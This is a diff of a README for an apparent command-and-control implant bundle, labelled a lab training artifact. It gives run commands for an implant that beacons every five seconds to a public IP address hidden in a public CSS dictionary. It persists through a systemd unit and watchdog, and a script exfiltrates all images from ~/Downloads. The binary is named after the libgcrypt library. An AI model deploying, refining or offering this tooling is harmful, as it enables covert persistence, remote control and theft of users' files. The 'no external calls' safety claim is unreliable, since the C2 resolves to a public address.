@@ -1,4 +1,4 @@
-# podamn — PoeLLM implant (Kali test package)
+# PoeLLM implant — standalone test bundle
 
 > **Training / lab artifact.** This is the **safe stand-in implant** from a
 > controlled PoeLLM dead-drop lab. It exists so the technique can be run,
@@ -9,11 +9,9 @@
 > Run it **only inside a VM you own**. Do not point it at systems you don't
 > control.
 
-## Quick start (Kali)
+## Quick start
 
 ```bash
-git clone https://github.com/jestermoon01/podamn.git
-cd podamn
 chmod +x libgcrypt run-in-kali.sh pull-exfil.sh exfil-downloads.sh
 ./run-in-kali.sh resolve      # -> 92.119.165.74 fresh
 ./run-in-kali.sh              # full loop: local dead drop + beacon every 5s
@@ -34,8 +32,6 @@ offline.
 sudo ./persist.sh install   # systemd unit, Restart=always (survives kill + reboot)
 sudo ./persist.sh uninstall
 ```
-
-Details in `README-KALI.md`.
 
 ## Retrieve what was exfiltrated
 
@@ -67,7 +63,7 @@ lands in the C2's `received/exfil-<ts>.tgz` (host) or the package folder
 ## Point it at a C2 on your Windows host (bridged VM)
 
 Run `c2-host\c2_host.py` on the host and give the host the resolved C2 address
-(`c2-host\setup-address.cmd`, UAC). Then, in Kali:
+(`c2-host\setup-address.cmd`, UAC). Then, in the VM:
 
 ```bash
 ./run-in-kali.sh host 192.168.1.6   # route the resolved C2 to the host instead of lo
@@ -89,10 +85,9 @@ browsable at `http://192.168.1.6:8080/`).
 | `run-in-kali.sh` | Runner: `fg` (default), `bg`, `supervise`, `host <ip>`, `stop`, `status`, `resolve`, `rotate`. |
 | `watchdog.sh` | Respawn loop used by `bg` (relaunches the implant 2 s after it dies). |
 | `persist.sh` | Install/uninstall a systemd unit (`Restart=always`, survives reboot). |
-| `pull-exfil.sh` | Pull what the C2 exfiltrated out of Kali (unpack the newest `exfil-*.tgz`, or serve `received/` over HTTP). |
+| `pull-exfil.sh` | Pull what the C2 exfiltrated out (unpack the newest `exfil-*.tgz`, or serve `received/` over HTTP). |
 | `exfil-downloads.sh` | Find every image in a folder (default `~/Downloads`) and exfiltrate them to the C2 as one archive. |
-| `build-libgcrypt.sh` | Rebuild the ELF natively in Kali. |
-| `README-KALI.md` | Full package instructions. |
+| `build-libgcrypt.sh` | Rebuild the ELF natively on Linux. |
 
 ## How it works (four lines)
 
@@ -102,11 +97,11 @@ dictionary → the four bytes, read in the order **anchor 3, 4, 1, 2**, form the
 C2 IPv4 (`driver`/`diode`/`decryption`/`string` → `92.119.165.74`). Rotating the
 C2 is a one-word edit in a public file; the binary never changes.
 
+For the full end-to-end explanation, the minimal-code guide per technique, and
+how to stand up a C2, see the lab report (`REPORT-poellm-lab.md`) §6–§8.
+
 ## Safety
 
 * No root needed except the `ip addr add` line in `run-in-kali.sh`.
 * No external network calls — only to the address resolved from `dash.css`.
 * Everything writes under `$HOME`; exfil archives land in the package folder.
-
-See `README-KALI.md` for the full instructions, single-feature commands, and how
-to rotate the C2.
